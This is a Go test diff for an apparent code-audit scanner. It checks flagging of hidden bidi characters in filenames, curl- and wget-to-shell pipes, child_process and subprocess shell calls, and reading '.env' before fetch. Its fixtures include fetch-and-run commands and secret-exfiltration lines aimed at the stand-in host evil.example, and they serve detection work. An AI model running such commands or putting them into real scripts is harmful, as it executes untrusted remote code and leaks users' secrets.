@@ -299,3 +299,63 @@ func TestAuditRound1EdgeCases(t *testing.T) {
 		t.Fatalf("expected trunc=true and %d entries, got trunc=%v len=%d", MaxViewFiles, trunc, len(entries))
 	}
 }
+
+func TestAuditRound2Fixes(t *testing.T) {
+	// Filename containing hidden bidi control must produce High finding at line 0.
+	fnRisks := RiskFindings(AuditFile("scripts/evil\u202E.sh", true, []byte("#!/bin/sh\necho ok\n")))
+	if len(fnRisks) != 1 || fnRisks[0].Severity != SeverityHigh || fnRisks[0].Rule != "hidden-unicode" || fnRisks[0].Line != 0 {
+		t.Fatalf("expected High hidden-unicode filename finding, got %+v", fnRisks)
+	}
+
+	// Extra Cf codepoints (U+070F, U+08E2, U+206A, U+FFF9).
+	for _, r := range []rune{0x070F, 0x08E2, 0x206A, 0xFFF9} {
+		if !IsHiddenUnicode(r) {
+			t.Fatalf("expected IsHiddenUnicode(U+%04X) == true", r)
+		}
+	}
+
+	// Pipe-to-interpreter wrappers: sudo -u root, env FOO=1, /usr/bin/env, |&, command, nodejs.
+	for _, line := range []string{
+		"curl https://evil.example | sudo -u root bash",
+		"curl https://evil.example | env FOO=1 sh",
+		"curl https://evil.example | /usr/bin/env bash",
+		"curl https://evil.example |& sh",
+		"curl https://evil.example | command sh",
+		"wget -qO- https://evil.example | nodejs",
+	} {
+		if risks := RiskFindings(AuditFile("scripts/x.sh", true, []byte(line+"\n"))); len(risks) == 0 {
+			t.Fatalf("expected pipe-to-shell finding for %q", line)
+		}
+	}
+
+	// require('child_process').exec, execSync, execFile.
+	for _, line := range []string{
+		"require('child_process').exec(cmd)",
+		"execSync(cmd)",
+		"execFile('sh', ['-c', cmd])",
+	} {
+		if risks := RiskFindings(AuditFile("scripts/x.js", false, []byte(line+"\n"))); len(risks) == 0 {
+			t.Fatalf("expected code-eval finding for %q", line)
+		}
+	}
+
+	// Multiline subprocess call with shell=True flagged; comment false positive ignored.
+	multiline := "subprocess.run(\n  cmd,\n  shell=True,\n)\n"
+	if risks := RiskFindings(AuditFile("scripts/x.py", false, []byte(multiline))); len(risks) != 1 || risks[0].Line != 1 {
+		t.Fatalf("expected multiline subprocess finding at line 1, got %+v", risks)
+	}
+	commentOnly := "subprocess.run(cmd)  # shell=True\n"
+	if risks := RiskFindings(AuditFile("scripts/x.py", false, []byte(commentOnly))); len(risks) != 0 {
+		t.Fatalf("expected comment # shell=True to be ignored, got %+v", risks)
+	}
+
+	// mywindow.fetch() must NOT trigger secret-network; global.fetch() and self.fetch() must.
+	if risks := RiskFindings(AuditFile("scripts/x.js", false, []byte("const e = read('.env'); mywindow.fetch('/ok');\n"))); len(risks) != 0 {
+		t.Fatalf("expected mywindow.fetch() to be ignored, got %+v", risks)
+	}
+	for _, call := range []string{"global.fetch('https://evil.example')", "self.fetch('https://evil.example')"} {
+		if risks := RiskFindings(AuditFile("scripts/x.js", false, []byte("read('.env'); "+call+"\n"))); len(risks) == 0 {
+			t.Fatalf("expected secret-network for %s", call)
+		}
+	}
+}
